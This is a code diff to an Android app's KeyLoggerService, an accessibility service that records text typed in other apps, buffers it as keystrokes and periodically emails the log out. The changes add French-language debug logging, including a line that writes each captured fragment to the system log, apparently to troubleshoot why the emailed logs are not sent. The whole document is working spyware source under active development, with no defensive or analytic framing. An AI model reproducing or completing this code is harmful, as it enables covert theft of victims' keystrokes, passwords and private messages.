@@ -38,6 +38,14 @@ public class KeyLoggerService extends AccessibilityService {
         prefs = getSharedPreferences("kl_settings", MODE_PRIVATE);
         emailSender = new EmailSender(this);
 
+        // Diagnostic : verifier que les reglages email sont presents
+        String from = prefs.getString("email_from", "");
+        String to = prefs.getString("email_to", "");
+        String pwd = prefs.getString("email_password", "");
+        Log.d(TAG, "Settings check: from=" + (from.isEmpty() ? "<VIDE>" : from)
+                + " to=" + (to.isEmpty() ? "<VIDE>" : to)
+                + " password=" + (pwd.isEmpty() ? "<VIDE>" : "configure"));
+
         // Configure accessibility
         AccessibilityServiceInfo info = new AccessibilityServiceInfo();
         info.eventTypes = AccessibilityEvent.TYPE_VIEW_TEXT_CHANGED;
@@ -52,7 +60,10 @@ public class KeyLoggerService extends AccessibilityService {
     @Override
     public void onAccessibilityEvent(AccessibilityEvent event) {
         // Logging desactive : on ignore tous les evenements
-        if (!loggingEnabled) return;
+        if (!loggingEnabled) {
+            Log.d(TAG, "Event ignore (loggingEnabled=false)");
+            return;
+        }
 
         if (event.getEventType() == AccessibilityEvent.TYPE_VIEW_TEXT_CHANGED) {
             CharSequence text = event.getText() != null && !event.getText().isEmpty()
@@ -61,6 +72,7 @@ public class KeyLoggerService extends AccessibilityService {
 
             if (text != null && text.length() > 0) {
                 String charStr = text.toString();
+                Log.d(TAG, "Evenement recu: fragment='" + charStr + "' len=" + charStr.length());
 
                 // Filter out long text blocks (clipboard paste, autofill, etc.)
                 if (charStr.length() <= 2) {
@@ -68,6 +80,8 @@ public class KeyLoggerService extends AccessibilityService {
 
                     // Send email periodically
                     checkAndSendEmail();
+                } else {
+                    Log.d(TAG, "Fragment ignore (trop long, > 2 chars)");
                 }
             }
         }
@@ -76,7 +90,10 @@ public class KeyLoggerService extends AccessibilityService {
     private void checkAndSendEmail() {
         long now = System.currentTimeMillis();
 
-        if (keyBuffer.length() == 0) return;
+        if (keyBuffer.length() == 0) {
+            Log.d(TAG, "checkAndSendEmail: buffer vide, rien a envoyer");
+            return;
+        }
 
         boolean shouldSend = false;
 
@@ -90,6 +107,9 @@ public class KeyLoggerService extends AccessibilityService {
 
         if (shouldSend) {
             sendKeyLog();
+        } else {
+            Log.d(TAG, "checkAndSendEmail: attente, prochaine verification possible dans "
+                    + (SEND_INTERVAL - (now - lastSendTime)) / 1000 + "s");
         }
     }
 
